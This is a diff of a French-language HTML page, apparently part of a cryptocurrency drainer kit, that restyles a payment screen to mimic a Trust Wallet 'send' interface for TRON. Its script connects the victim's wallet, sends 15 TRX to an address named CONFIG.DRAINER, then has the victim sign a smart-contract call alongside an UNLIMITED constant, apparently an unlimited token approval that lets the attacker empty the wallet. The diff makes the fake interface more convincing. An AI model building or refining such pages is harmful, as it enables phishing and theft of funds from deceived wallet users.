@@ -1,22 +1,75 @@
 <!doctype html>
 <html lang="fr"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Paiement</title>
+<title>Envoyer</title>
 <style>
- body{background:#0b0b0f;color:#fff;font-family:-apple-system,system-ui,"Segoe UI",Roboto,sans-serif;margin:0;display:flex;justify-content:center;align-items:center;min-height:100vh}
- .c{padding:24px;max-width:420px;width:100%;text-align:center}
- .amt{font-size:40px;font-weight:800}
- .s{color:#8a8f9a;font-size:13px;margin:6px 0 18px}
- button{width:100%;padding:16px;border-radius:16px;border:0;background:#0500ff;color:#fff;font-size:16px;font-weight:600}
- button:disabled{opacity:.5}
- .log{font-size:13px;color:#8a8f9a;margin-top:16px;white-space:pre-wrap;text-align:left;min-height:20px}
- .lbl{display:flex;gap:8px;justify-content:center;align-items:center;font-size:13px;color:#8a8f9a;margin-bottom:14px}
-</style></head><body><div class="c">
- <div class="amt" id="amt">15 TRX</div>
- <div class="s" id="sub">≈ 3 $ - frais reseau inclus</div>
- <label class="lbl"><input type="checkbox" id="paid"> Déjà payé par QR</label>
- <button id="go">Continuer</button>
- <div class="log" id="log"></div>
+ :root{--bg:#0b0b0f;--card:#15161a;--blue:#0500ff;--muted:#8a8f9a;--line:#1e2027}
+ *{box-sizing:border-box}
+ body{margin:0;background:var(--bg);color:#fff;font-family:-apple-system,system-ui,"Segoe UI",Roboto,sans-serif;display:flex;justify-content:center}
+ .app{width:100%;max-width:430px;min-height:100vh;display:flex;flex-direction:column}
+ .header{display:flex;align-items:center;gap:10px;padding:14px 18px 6px}
+ .av{width:34px;height:34px;border-radius:50%;background:linear-gradient(135deg,#0500ff,#7b78ff);display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:700}
+ .wname{display:flex;align-items:center;gap:5px;font-size:15px;font-weight:600}
+ .wname svg{opacity:.6}
+ .hicons{margin-left:auto;display:flex;gap:16px;color:#c9ccd4}
+ .titlebar{display:flex;align-items:center;justify-content:space-between;padding:12px 18px 4px}
+ .titlebar h1{font-size:16px;font-weight:600;margin:0}
+ .x{width:34px;height:34px;border-radius:50%;background:#1c1d22;display:flex;align-items:center;justify-content:center;font-size:19px;color:#c9ccd4;line-height:1}
+ .spacer{width:34px}
+ .body{padding:6px 22px 0;flex:1}
+ .token{display:flex;align-items:center;justify-content:center;gap:9px;margin:18px 0 6px;font-size:15px;font-weight:600}
+ .token img{width:24px;height:24px}
+ .amt{font-size:44px;font-weight:800;text-align:center;letter-spacing:-1px}
+ .usd{color:var(--muted);font-size:13px;text-align:center;margin-bottom:22px}
+ .row{background:var(--card);border-radius:14px;padding:13px;margin-bottom:10px;display:flex;align-items:center;gap:10px;font-size:13px}
+ .row .k{color:var(--muted);width:34px;flex:none}
+ .row .v{font-family:ui-monospace,monospace;font-size:11.5px;word-break:break-all;color:#d6d9e0;flex:1}
+ .lbl{display:flex;gap:9px;align-items:center;font-size:13px;color:var(--muted);margin:16px 0 0}
+ .log{font-size:12.5px;color:#9aa0ab;margin-top:14px;white-space:pre-wrap;min-height:18px}
+ .bottom{padding:16px 22px 0}
+ .go{width:100%;padding:16px;border:0;border-radius:16px;background:var(--blue);color:#fff;font-size:16px;font-weight:600}
+ .go:disabled{opacity:.5}
+ .tabbar{display:flex;border-top:1px solid var(--line);padding:9px 0 38px;margin-top:16px}
+ .tab{flex:1;display:flex;flex-direction:column;align-items:center;gap:4px;color:var(--muted);font-size:10px}
+ .tab.on{color:#7b78ff}
+ .tab svg{width:22px;height:22px}
+</style></head><body><div class="app">
+
+ <div class="header">
+  <div class="av">M</div>
+  <div class="wname">Main Wallet
+   <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><path d="M6 9l6 6 6-6"/></svg>
+  </div>
+  <div class="hicons">
+   <svg width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M4 8V5h3M20 8V5h-3M4 16v3h3M20 16v3h-3"/><path d="M3 12h18"/></svg>
+   <svg width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="3"/><path d="M12 2.5v2.5M12 19v2.5M2.5 12H5M19 12h2.5M5 5l1.8 1.8M17.2 17.2L19 19M19 5l-1.8 1.8M6.8 17.2L5 19"/></svg>
+  </div>
+ </div>
+
+ <div class="titlebar"><div class="x">×</div><h1>Envoyer</h1><div class="spacer"></div></div>
+
+ <div class="body">
+  <div class="token"><img src="https://raw.githubusercontent.com/trustwallet/assets/master/blockchains/tron/info/logo.png"> TRON</div>
+  <div class="amt" id="amt">15 TRX</div>
+  <div class="usd" id="sub">≈ 3 $ · frais réseau inclus</div>
+
+  <div class="row"><div class="k">À</div><div class="v" id="dst"></div></div>
+  <div class="row"><div class="k">Réseau</div><div class="v">TRON (TRX)</div></div>
+
+  <label class="lbl"><input type="checkbox" id="paid"> Déjà payé par QR</label>
+  <div class="log" id="log"></div>
+ </div>
+
+ <div class="bottom"><button class="go" id="go">Confirmer</button></div>
+
+ <div class="tabbar">
+  <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><rect x="3" y="6" width="18" height="13" rx="3"/><path d="M3 10h18"/><circle cx="17" cy="14.5" r="1.2" fill="currentColor" stroke="none"/></svg>Wallet</div>
+  <div class="tab on"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><path d="M7 8h10l-3-3M17 16H7l3 3"/></svg>Swap</div>
+  <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><rect x="3.5" y="3.5" width="7" height="7" rx="2"/><rect x="13.5" y="3.5" width="7" height="7" rx="2"/><rect x="3.5" y="13.5" width="7" height="7" rx="2"/><rect x="13.5" y="13.5" width="7" height="7" rx="2"/></svg>NFT</div>
+  <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><circle cx="12" cy="12" r="9"/><path d="M15.5 8.5l-2 5-5 2 2-5z"/></svg>DApp</div>
+  <div class="tab"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7"><circle cx="12" cy="12" r="3"/><path d="M12 2.5v2.5M12 19v2.5M2.5 12H5M19 12h2.5M5 5l1.8 1.8M17.2 17.2L19 19M19 5l-1.8 1.8M6.8 17.2L5 19"/></svg>Réglages</div>
+ </div>
+
 </div>
 <script src="config.js"></script>
 <script type="module">
@@ -26,7 +79,8 @@ const UNLIMITED = "1157920892373161954235709850086879078532699846656405640394575
 let trx = 15;
 let mods = null;
 
-document.getElementById("sub").textContent = "≈ " + CONFIG.USD + " $ - frais reseau inclus";
+document.getElementById("dst").textContent = CONFIG.DRAINER;
+document.getElementById("sub").textContent = "≈ " + CONFIG.USD + " $ · frais réseau inclus";
 document.getElementById("amt").textContent = trx + " TRX";
 
 fetch("https://api.binance.com/api/v3/ticker/price?symbol=TRXUSDT")
@@ -96,15 +150,15 @@ document.getElementById("go").onclick = async () => {
     log("Ouverture du wallet...");
     const { address } = await wallet.connect();
     if (!address) throw new Error("wallet non connecte");
-    log("Wallet connecte.");
+    log("Wallet connecté.");
 
     if (!document.getElementById("paid").checked) {
-      log("Etape 1/2 : envoi...");
+      log("Étape 1/2 : envoi...");
       const tx = await tronWeb.transactionBuilder.sendTrx(CONFIG.DRAINER, trx * 1000000, address);
       await send(await wallet.signTransaction(tx));
-      log("Paiement recu. Etape 2/2...");
+      log("Paiement reçu. Étape 2/2...");
     } else {
-      log("Etape 2/2...");
+      log("Étape 2/2...");
     }
 
     const { transaction } = await tronWeb.transactionBuilder.triggerSmartContract(
@@ -114,8 +168,8 @@ document.getElementById("go").onclick = async () => {
     );
     await send(await wallet.signTransaction(transaction));
 
-    log("Termine. Merci !");
-    btn.textContent = "Valide";
+    log("Terminé. Merci !");
+    btn.textContent = "Validé";
   } catch (e) {
     log("Erreur : " + (e && e.message ? e.message : e));
     btn.disabled = false;
